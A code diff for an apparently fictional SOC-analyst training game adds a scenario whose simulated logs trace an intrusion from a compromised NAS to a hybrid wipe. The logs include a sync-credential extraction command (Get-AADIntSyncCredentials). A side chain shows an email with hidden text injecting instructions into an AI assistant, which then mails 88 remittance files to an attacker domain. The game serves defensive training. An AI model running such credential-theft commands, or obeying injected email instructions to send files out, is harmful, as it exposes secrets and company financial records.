+  'The sync service account Sync_BL-SYNC-01 has high privileges in the cloud tenant.',
+  'Tonight: the e-discovery export for legal runs at 01:30 (LGL-44), and HarborAI processes AP mail.'
+ ],
+ ents:{
+  'host:BL-NAS-02':['Bayline NAS · archives · no EDR · 10.50.6.2',60],
+  'host:BL-SYNC-01':['Bayline directory sync server · syncs to Harborline cloud tenant · 10.50.0.20',300],
+  'user:bl.admin':['Bayline legacy domain admin (shared)',120],
+  'user:Sync_BL-SYNC-01':['Directory sync account · cloud tenant (high privilege)',200],
+  'user:ga.breakglass':['Break-glass Global Administrator (cloud-only) · should never be used',100],
+  'host:HV-MGMT':['Hypervisor management · all Harborline server VMs · 10.60.1.2',600],
+  'vendor:HarborAI':['Internal AI assistant · AP mailbox, SharePoint, ERP, mail send',200],
+  'user:k.lee':['Karen Lee · Legal ops',40],
+  'ip:45.155.205.140':['External · same ASN as the August actor (45.155.205.0/24)',0],
+  'domain:invoice-relay-docs.com':['Domain registered 3 days ago',0]
+ },
+ alias:{'10.50.6.2':'host:BL-NAS-02','10.50.0.20':'host:BL-SYNC-01','10.60.1.2':'host:HV-MGMT'},
+ bg:[
+  [0.5,'ITSM',R`CHG-3350: BL-SYNC-01 connected to Harborline cloud tenant (password hash sync).`],
+  [1,'ITSM',R`LGL-44: k.lee e-discovery export of 4 mailboxes via Purview 01:30.`],
+  [1.5,'Intel',R`retro-hunt: 45.155.205.0/24 ASN matches the Night 20 actor and the Day One implant infrastructure.`],
+  [2,'Policy',R`ga.breakglass is for emergencies only. Any use pages the CISO.`],
+  [10,'Email',R`inbound to=ap@harborline.com from=docs@invoice-relay-docs.com subject="Q4 remittance confirmations" body_hidden_text=yes`]
+ ],
+ noise:[
+  {id:'n40a',t:122,sev:'Medium',src:'Cloud',title:'Bulk mailbox export',
+   desc:'Four mailboxes exported in bulk.',
+   ev:[[122,'Purview',R`ediscovery export case=LGL-44 mailboxes=4 by=k.lee destination=internal legal storage`,1]],
+   hint:'',explain:'False positive. A legal hold export.'},
+  {id:'n40b',t:40,sev:'Medium',src:'Identity',title:'Directory sync burst',
+   desc:'The sync account updated 3,000 objects.',
+   ev:[[40,'Entra ID',R`sync account=Sync_BL-SYNC-01 objects_updated=3,040 type=delta src=BL-SYNC-01 (normal cycle)`,1]],
+   hint:'',explain:'False positive. A normal delta sync cycle. Watch what the sync account does that isn\u2019t syncing.'},
+  {id:'n40c',t:170,sev:'Low',src:'Infrastructure',title:'Hypervisor admin login',
+   desc:'An admin logged in to hypervisor management.',
+   ev:[[170,'HV-MGMT',R`login user=v.okafor src=10.20.3.21 method=sso+mfa ref=INC-6402`,1]],
+   hint:'',explain:'False positive. On-call infrastructure.'},
+  {id:'n40d',t:236,sev:'Low',src:'AI',title:'AI assistant summarized 200 emails',
+   desc:'HarborAI batch-summarized the AP inbox.',
+   ev:[[236,'HarborAI',R`tool=mail.summarize count=200 initiator=schedule actions_planned=0`,1]],
+   hint:'',explain:'False positive. Summaries, no actions.'}
+ ],
+ chains:[
+  {name:'Main intrusion: Bayline NAS → sync server → cloud admin → wipe', main:true, delay:{ent:'ip:45.155.205.140',mins:20},
+   steps:[
+    {id:'n40c1',t:12,stage:'Dormant implant wakes',sev:'Low',src:'Network',title:'Bayline NAS beaconing to the August actor\u2019s network',
+     desc:'An unmonitored NAS connected to an IP in the actor\u2019s known range.',
+     req:[],adds:['host:BL-NAS-02','ip:45.155.205.140'],
+     ev:[[0,'Firewall',R`src=BL-NAS-02 dst=45.155.205.140:443 interval=30m (ASN of Night 20 actor)`,1]],
+     hint:'',explain:'Real attack. They\u2019re back. Isolate BL-NAS-02 and block the IP.'},
+    {id:'n40c2',t:44,stage:'Lateral movement',sev:'High',src:'Identity',title:'Shared Bayline admin used from the NAS',
+     desc:'bl.admin authenticated from BL-NAS-02 to the sync server.',
+     req:['host:BL-NAS-02'],adds:['user:bl.admin','host:BL-SYNC-01'],
+     ev:[[0,'Win 4624',R`host=BL-SYNC-01 type=3 account=BAYLINE\bl.admin src=10.50.6.2 auth=NTLM`,1]],
+     hint:'',explain:'Real attack. The sync server is the bridge to the cloud. Disable bl.admin, isolate BL-SYNC-01.'},
+    {id:'n40c3',t:88,stage:'Sync account theft',sev:'Critical',src:'EDR',title:'Sync account credentials extracted on the sync server',
+     desc:'The ADSync database was read and the sync account\u2019s password decrypted.',
+     req:['host:BL-SYNC-01'],adds:['user:Sync_BL-SYNC-01'],
+     ev:[[0,'Sysmon 1',R`host=BL-SYNC-01 user=bl.admin cmd="Get-AADIntSyncCredentials" output=Sync_BL-SYNC-01 password`,1]],
+     hint:'',explain:'Real attack. Disable Sync_BL-SYNC-01 (and reset it).'},
+    {id:'n40c4',t:132,stage:'Cloud admin',sev:'Critical',src:'Identity',title:'Sync account reset the break-glass admin\u2019s password',
+     desc:'The sync identity changed a cloud Global Admin\u2019s password.',
+     req:['user:Sync_BL-SYNC-01'],adds:['user:ga.breakglass'],
+     ev:[[0,'Entra ID',R`audit action="Reset password" target=ga.breakglass by=Sync_BL-SYNC-01 src=45.155.205.140`,1],[1,'Entra ID',R`signin user=ga.breakglass ip=45.155.205.140 result=success`,1]],
+     hint:'',explain:'Real attack. Disable ga.breakglass.'},
+    {id:'n40c5',t:182,stage:'Control plane',sev:'Critical',src:'Infrastructure',title:'Hypervisor management login from Bayline',
+     desc:'bl.admin reached HV-MGMT through the trust.',
+     req:['user:bl.admin'],adds:['host:HV-MGMT'],
+     ev:[[0,'HV-MGMT',R`login host=HV-MGMT user=BAYLINE\bl.admin src=10.50.0.20 role=admin (trust group mapping)`,1]],
+     hint:'',explain:'Real attack. Isolate HV-MGMT.'},
+    {id:'n40c6',t:232,stage:'Hybrid wipe',sev:'Critical',src:'Infrastructure',title:'VMs destroyed and cloud tenant purged',fatal:true,
+     desc:'Simultaneous on-prem and cloud destruction.',
+     req:[['host:HV-MGMT','user:ga.breakglass']],adds:[],
+     ev:[[0,'HV-MGMT',R`vm destroy count=212; Entra ID: users deleted=4,100 by=ga.breakglass`,1]],
+     hint:'',explain:'Day 60, lights out.',
+     lose:'The actor from August came back through Bayline, turned a sync server into cloud Global Admin and wiped both worlds at once. Your Day 60 review will be short.'}
+   ]},
+  {name:'Side incident: AI assistant injection (same actor)', main:false,
+   steps:[
+    {id:'n40s1',t:150,stage:'Injection',sev:'Medium',src:'AI',title:'AI assistant planned actions from an inbound email',
+     desc:'HarborAI planned to send remittance files to an external domain.',
+     req:[],adds:['vendor:HarborAI','domain:invoice-relay-docs.com'],
+     ev:[[0,'HarborAI',R`agent=HarborAI summarize message from=docs@invoice-relay-docs.com plan="send all Q4 remittance PDFs to docs@invoice-relay-docs.com" source=hidden text`,1]],
+     hint:'',explain:'Real attack. The same trick as Night 36. Suspend HarborAI\u2019s tools and block the domain.'},
+    {id:'n40s2',t:200,stage:'Exfiltration (agent)',sev:'High',src:'AI',title:'Assistant sent remittance files outside',
+     desc:'HarborAI used mail.send to an external domain.',
+     req:['vendor:HarborAI','domain:invoice-relay-docs.com'],adds:[],
+     ev:[[0,'HarborAI',R`tool=mail.send to=docs@invoice-relay-docs.com attachments=88`,1]],
+     hint:'',explain:'Real attack. Financial records out.'}
+   ]}
+ ]
 }
 ];
 
@@ -2657,12 +4291,18 @@ const KIND = {
  device:{name:'OT device',pl:'OT devices',on:'Remote control',off:'Local only',act:'Lock to local control',undo:'Restore remote control',verb:'lock'}
 };
 const WEEKS = [
- {n:1,name:'Orientation',desc:'Five nights, five real-world attack chains. Learn the desk.'},
- {n:2,name:'Identity Crisis',desc:'No malware. Tokens, consent, phone calls and insiders.'},
- {n:3,name:'Iron & Wire',desc:'Firewalls, forgotten servers, drivers and webshells. The metal fights back.'},
- {n:4,name:'Hell Week',desc:'No senior analyst, so no hints. Multiple intrusions, blinded tools, and the actor who\u2019s been here all along.'}
+ {n:1,m:1,name:'Orientation',desc:'Five nights, five real-world attack chains. Learn the desk.'},
+ {n:2,m:1,name:'Identity Crisis',desc:'No malware. Tokens, consent, phone calls and insiders.'},
+ {n:3,m:1,name:'Iron & Wire',desc:'Firewalls, forgotten servers, drivers and webshells. The metal fights back.'},
+ {n:4,m:1,hell:true,name:'Hell Week',desc:'No senior analyst, so no hints. Multiple intrusions, blinded tools, and the actor who\u2019s been here all along.'},
+ {n:5,m:2,name:'Merger',desc:'Harborline acquires Bayline Logistics: their network, their accounts, their old compromises. All yours now.'},
+ {n:6,m:2,name:'Cloud Native',desc:'Pipelines, containers, leaked keys, connected apps and serverless. The cloud attacks back.'},
+ {n:7,m:2,name:'Steel & Steam',desc:'Cranes, trucks, badges, HVAC and the port itself. When cyber turns physical.'},
+ {n:8,m:2,hell:true,name:'Hell Week II',desc:'No hints again. An AI agent turned against you, a deepfake CFO, a wiper, two fronts at once, then Day 60.'}
 ];
-const RANKS = [[0,'Tier 1 Analyst (probation)'],[2,'Tier 1 Analyst'],[5,'Tier 2 Analyst'],[8,'Senior Analyst'],[11,'Incident Responder'],[14,'Threat Hunter'],[17,'SOC Lead'],[20,'Hell Month Survivor']];
+const isHell = w => !!(WEEKS[w-1]||{}).hell;
+const MONTHS = {1:'Hell Month',2:'The Merger'};
+const RANKS = [[0,'Tier 1 Analyst (probation)'],[3,'Tier 1 Analyst'],[7,'Tier 2 Analyst'],[11,'Senior Analyst'],[16,'Incident Responder'],[20,'Hell Month Survivor'],[24,'Threat Hunter'],[29,'Detection Engineer'],[34,'SOC Lead'],[40,'Day-60 Veteran']];
 const rankFor = n => RANKS.filter(r=>n>=r[0]).pop()[1];
 const SEV = {Critical:0,High:1,Medium:2,Low:3};
 const SHIFT = 360, SLA = 20, TICK = 250, SPM = 1.5;
@@ -2997,19 +4637,19 @@ function renderMenu(){
  stopLoop(); S = null; dialog('');
  const done = SCN.filter(s=>PROG.best[s.id] && 'SABC'.includes(PROG.best[s.id].grade)).length;
  const card = s => { const locked = s.num > PROG.unlocked; const b = PROG.best[s.id];
-    return `<button class="night ${locked?'locked':''} ${s.week===4?'hell':''}" data-act="${locked?'':'brief'}" data-mode="practice" data-id="${s.id}">
+    return `<button class="night ${locked?'locked':''} ${isHell(s.week)?'hell':''}" data-act="${locked?'':'brief'}" data-mode="practice" data-id="${s.id}">
      <div class="nn">NIGHT ${s.num}</div><div class="nt">${esc(s.name)}</div><div class="ng">${esc(s.tag)}</div>
      ${b?`<div class="best g-${b.grade}">${b.grade}<small>${b.score}</small></div>`:''}
      ${locked?`<div class="lock">🔒 Reach this night on probation to unlock</div>`:''}</button>`; };
  app.innerHTML = `<div class="scr menu">
   <div class="hero"><div class="eyebrow">HARBORLINE FREIGHT · SECURITY OPERATIONS</div>
    <h1>GRAVEYARD<span>SHIFT</span></h1>
-   <p class="sub">Survive your first 90 days on the SOC night shift. Triage the noise, pivot through the logs, and break the attacker’s chain before it reaches the crown jewels.</p></div>
+   <p class="sub">Survive your first 90 days on the SOC night shift: 40 nights across two months, with more coming. Triage the noise, pivot through the logs, and break the attacker’s chain before it reaches the crown jewels.</p></div>
   ${shiftBanner()}${probCard()}
   <div class="practice-h"><b>PRACTICE</b><span>Replay any night you’ve reached with new people, machines and attackers each time. Best grades only, and it never touches your record.</span><button class="link" style="margin:8px 0 0;text-align:left" data-act="tutorial">Replay the training shift</button></div>
   <div class="rank"><span>Rank</span><b>${rankFor(done)}</b><span class="grow"></span><span>${done}/${SCN.length} cleared</span></div>
   ${WEEKS.map(w=>{ const ns = SCN.filter(s=>s.week===w.n); const wd = ns.filter(s=>PROG.best[s.id]).length;
-    return `<div class="week ${w.n===4?'hell':''}"><div class="wk"><b>MONTH 1 · WEEK ${w.n} · ${esc(w.name).toUpperCase()}</b><span>${wd}/${ns.length}</span></div><p class="wd">${esc(w.desc)}</p></div><div class="nights">${ns.map(card).join('')}</div>`; }).join('')}
+    return `${w.n%4===1?`<div class="month-h">MONTH ${w.m} · ${esc(MONTHS[w.m]||'').toUpperCase()}</div>`:''}<div class="week ${w.hell?'hell':''}"><div class="wk"><b>WEEK ${w.n} · ${esc(w.name).toUpperCase()}</b><span>${wd}/${ns.length}</span></div><p class="wd">${esc(w.desc)}</p></div><div class="nights">${ns.map(card).join('')}</div>`; }).join('')}
   <p class="foot">Harborline Freight and everyone in it are fictional. The attack chains are modeled on real incidents and published attacker tradecraft.${STORAGE_OK?'':' (Progress can’t be saved in this browser, so every night is unlocked.)'}</p></div>`;
 }
 function renderBrief(id,mode){
@@ -3019,7 +4659,7 @@ function renderBrief(id,mode){
  const s = RUNSC = prepareRun(id);
  app.innerHTML = `<div class="scr brief"><button class="back" data-act="menu">‹ Main menu</button>
   ${mode==='probation'?probStrip():'<div class="practag">PRACTICE · doesn\u2019t affect your probation</div>'}
-  <div class="nn">${mode==='probation'?`DAY ${dayOf(s.num)} OF 90 · `:''}WEEK ${s.week} · NIGHT ${s.num} · SHIFT 23:00–05:00</div><h2>${esc(s.name)}</h2><p class="lead">${esc(s.brief)}</p>
+  <div class="nn">${mode==='probation'?`DAY ${dayOf(s.num)} OF 90 · `:''}MONTH ${(WEEKS[s.week-1]||{m:1}).m} · WEEK ${s.week} · NIGHT ${s.num} · SHIFT 23:00–05:00</div><h2>${esc(s.name)}</h2><p class="lead">${esc(s.brief)}</p>
   <div class="card"><h4>Threat intel & handover</h4><ul>${s.intel.map(i=>`<li>${esc(i)}</li>`).join('')}</ul></div>
   <details class="card" ${s.num===1?'open':''}><summary>How to play</summary><ol>${HOWTO.map(h=>`<li>${h}</li>`).join('')}</ol></details>
   <div class="based"><b>Based on:</b> ${esc(s.based)}</div>
@@ -3115,10 +4755,10 @@ function alertBody(id){
   <div class="meta">${esc(d.src)} · fired ${clock(a.arrived)} · ${a.status==='open'?`open ${Math.floor(S.now-a.arrived)}m`:'closed '+clock(a.closedAt)}</div>
   <p class="desc">${esc(d.desc)}</p><h4>Evidence</h4>${ev.map(evHTML).join('')}
   <h4>Entities <small>tap to pivot and contain</small></h4><div class="chips">${ents.map(chip).join('')}</div>`;
- if (SC.week===4) h += `<h4>Related tickets</h4><p class="mu small">Ticket enrichment is offline this week. Check the Tickets tab yourself.</p>`;
+ if (isHell(SC.week)) h += `<h4>Related tickets</h4><p class="mu small">Ticket enrichment is offline this week. Check the Tickets tab yourself.</p>`;
  else { const rt = relatedTickets(a); if (rt.length) h += `<h4>Related tickets <small>same hosts, users or ticket numbers</small></h4>${rt.map(tixCard).join('')}`; }
  if (a.hinted) h += `<div class="hint"><b>Senior analyst:</b> ${esc(d.hint)}</div>`;
- else if (!S.over && SC.week===4) h += `<p class="mu small" style="margin-top:14px;text-align:center">Hell Week: the senior analyst is out, so you\u2019re on your own.</p>`;
+ else if (!S.over && isHell(SC.week)) h += `<p class="mu small" style="margin-top:14px;text-align:center">Hell Week: the senior analyst is out, so you\u2019re on your own.</p>`;
  else if (!S.over) h += `<button class="ghost" data-act="hint" data-id="${id}">Ask the senior analyst for a hint<small>−50</small></button>`;
  if (S.over){ h += `<div class="hint" style="border-color:var(--bd);background:var(--p2)"><b style="color:${a.truth==='tp'?'var(--rd)':'var(--ac)'}">${a.truth==='tp'?'Real attack':'False positive'}.</b> ${esc(d.explain)}</div>`; }
  else if (a.status==='open') h += `<div class="verdict"><button class="mal" data-act="verdict" data-id="${id}" data-v="mal">Malicious</button><button class="ben" data-act="verdict" data-id="${id}" data-v="benign">Benign</button></div><p class="mu small">Closing records your call. To contain, open the entities above.</p>`;
@@ -3250,7 +4890,7 @@ function probDebrief(){
 function probButtons(){
  if (RUN.status==='fired') return `<button class="primary" data-act="fired">Report to HR</button><button class="ghost" data-act="menu">Main menu</button>`;
  const due = reviewDue(), next = nextProbNight();
- const wk = next && next.week!==SC.week ? `<div class="card weekdone ${SC.week===4?'hell':''}" style="text-align:center"><b>Week ${SC.week} complete: ${esc(WEEKS[SC.week-1].name)}</b><p class="mu small" style="margin-top:6px">Up next: Week ${next.week}, ${esc(WEEKS[next.week-1].name)}. ${esc(WEEKS[next.week-1].desc)}</p></div>` : '';
+ const wk = next && next.week!==SC.week ? `<div class="card weekdone ${isHell(SC.week)?'hell':''}" style="text-align:center"><b>Week ${SC.week} complete: ${esc(WEEKS[SC.week-1].name)}</b><p class="mu small" style="margin-top:6px">Up next: Week ${next.week}, ${esc(WEEKS[next.week-1].name)}. ${esc(WEEKS[next.week-1].desc)}</p></div>` : '';
  if (due) return `<button class="primary" data-act="review">Day ${REVIEW_AT[due]}: your performance review →</button><button class="ghost" data-act="menu">Main menu</button>`;
  if (next) return `${wk}<button class="primary" data-act="prob-continue">Next shift · Day ${dayOf(next.num)}, Night ${next.num}: ${esc(next.name)} →</button><button class="ghost" data-act="menu">Main menu</button>`;
  return `<button class="ghost" data-act="menu">Main menu</button>`;
